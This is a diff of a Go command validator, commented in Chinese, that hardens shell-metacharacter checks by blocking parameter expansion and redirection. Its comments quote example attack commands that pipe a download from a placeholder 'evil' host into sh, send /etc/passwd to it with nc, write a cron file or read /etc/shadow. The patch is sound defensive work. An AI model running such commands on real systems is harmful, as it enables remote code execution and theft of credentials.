@@ -7,8 +7,8 @@
 // 校验项与原 controlplane 实现完全一致（保持字节级等价）：
 //   - 非空
 //   - 长度 <= maxCommandLen (4096)
-//   - 不含危险 shell 元字符：\n \r ; $() ` | 单个 &
-//   - 允许合法模式：&& >& &>
+//   - 不含危险 shell 元字符：\n \r ; $() ${} ` | > < 单个 &
+//   - 允许合法模式：&&
 package service
 
 import (
@@ -26,9 +26,10 @@ const maxCommandLen = 4096
 // 校验项：
 //   - 非空（调用方应已校验，此处兜底）。
 //   - 长度 <= maxCommandLen (4096)，防超长命令撑爆存储/日志或携带二进制载荷。
-//   - 不含危险 shell 元字符：换行符 \n \r、分号 ;、命令替换 $() `、单个 &（后台执行）、
-//     管道符 |（安全加固：拦截管道符防 `curl evil/x | sh` 这类管道注入）。
-//   - 允许的合法模式：&&（命令链接符，第 81 行特殊处理）、>& / &>（重定向操作符）。
+//   - 不含危险 shell 元字符：换行符 \n \r、分号 ;、命令替换 $() `、变量展开 ${}、
+//     单个 &（后台执行）、管道符 |（安全加固：拦截管道符防 `curl evil/x | sh` 这类管道注入）、
+//     重定向 > <（安全加固：拦截任意文件写/读，如 `echo x > /etc/cron.d/x`、`cat < /etc/shadow`）。
+//   - 允许的合法模式：&&（命令链接符，特殊处理）。
 //
 // 安全考量（管道符拦截）：
 //   - 原实现注释明写"管道符 | 暂不拦截"，导致 `curl evil/x | sh`、`cat /etc/passwd | nc evil 1234`
@@ -58,6 +59,9 @@ func ValidateCommand(command string) error {
 	if strings.Contains(command, "$(") {
 		return errors.New("command contains command substitution metacharacter ('$()'): rejected")
 	}
+	if strings.Contains(command, "${") {
+		return errors.New("command contains parameter expansion metacharacter ('${}'): rejected")
+	}
 	if strings.Contains(command, "`") {
 		return errors.New("command contains backtick metacharacter: rejected")
 	}
@@ -66,10 +70,16 @@ func ValidateCommand(command string) error {
 	if strings.Contains(command, "|") {
 		return errors.New("command contains pipe metacharacter ('|'): rejected")
 	}
-	// 检测单个 &（后台执行），允许合法模式 &&、>&、&>（与 agent 端逻辑一致）。
+	// 安全加固（2026-12）：拦截重定向 > <。agent 通常以 root 运行，放行重定向等于
+	// 允许写任意文件（覆盖 authorized_keys / cron / systemd unit）或读任意文件。
+	if strings.Contains(command, ">") {
+		return errors.New("command contains output redirection metacharacter ('>'): rejected")
+	}
+	if strings.Contains(command, "<") {
+		return errors.New("command contains input redirection metacharacter ('<'): rejected")
+	}
+	// 检测单个 &（后台执行），允许合法模式 &&（与 agent 端逻辑一致）。
 	cmd := command
-	cmd = strings.ReplaceAll(cmd, ">&", "")
-	cmd = strings.ReplaceAll(cmd, "&>", "")
 	cmd = strings.ReplaceAll(cmd, "&&", "")
 	if strings.Contains(cmd, "&") {
 		return errors.New("command contains background operator metacharacter ('&'): rejected")
